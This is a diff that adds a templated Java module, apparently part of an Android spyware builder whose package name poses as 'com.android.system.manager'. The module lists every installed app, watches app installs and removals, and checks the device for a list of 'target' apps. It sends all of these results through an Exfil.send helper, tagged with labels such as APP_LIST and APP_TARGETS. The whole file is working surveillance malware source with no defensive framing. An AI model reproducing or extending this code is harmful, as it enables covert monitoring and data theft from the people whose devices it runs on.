@@ -1,0 +1,65 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageInfo;
+import android.content.pm.PackageManager;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.util.List;
+
+public class AppInventory {
+
+    public static void scan(Context ctx) {
+        try {
+            PackageManager pm = ctx.getPackageManager();
+            List<PackageInfo> pkgs = pm.getInstalledPackages(0);
+            StringBuilder sb = new StringBuilder();
+            for (PackageInfo pi : pkgs) {
+                String label = "";
+                try { label = pm.getApplicationLabel(pi.applicationInfo).toString(); }
+                catch (Exception ignored) {}
+                if (sb.length() > 0) sb.append("\n");
+                sb.append(pi.packageName)
+                  .append("|").append(label)
+                  .append("|").append(pi.versionName != null ? pi.versionName : "")
+                  .append("|").append(pi.firstInstallTime);
+            }
+            Exfil.send("APP_LIST", sb.toString());
+        } catch (Exception e) {
+            Exfil.send("DEBUG", "APP_INVENTORY: " + e.getMessage());
+        }
+    }
+
+    public static void onPackageAdded(Context ctx, String pkg) {
+        try {
+            PackageManager pm = ctx.getPackageManager();
+            PackageInfo pi = pm.getPackageInfo(pkg, 0);
+            String label = "";
+            try { label = pm.getApplicationLabel(pi.applicationInfo).toString(); }
+            catch (Exception ignored) {}
+            String entry = pi.packageName + "|" + label
+                + "|" + (pi.versionName != null ? pi.versionName : "")
+                + "|" + pi.firstInstallTime;
+            Exfil.send("APP_ADDED", entry);
+        } catch (Exception ignored) {}
+    }
+
+    public static void onPackageRemoved(String pkg) {
+        Exfil.send("APP_REMOVED", pkg);
+    }
+
+    public static void checkTargets(Context ctx, String[] targets) {
+        PackageManager pm = ctx.getPackageManager();
+        StringBuilder found = new StringBuilder();
+        for (String t : targets) {
+            try {
+                pm.getPackageInfo(t.trim(), 0);
+                if (found.length() > 0) found.append(",");
+                found.append(t.trim());
+            } catch (PackageManager.NameNotFoundException ignored) {}
+        }
+        Exfil.send("APP_TARGETS", found.length() == 0 ? "none" : found.toString());
+    }
+}
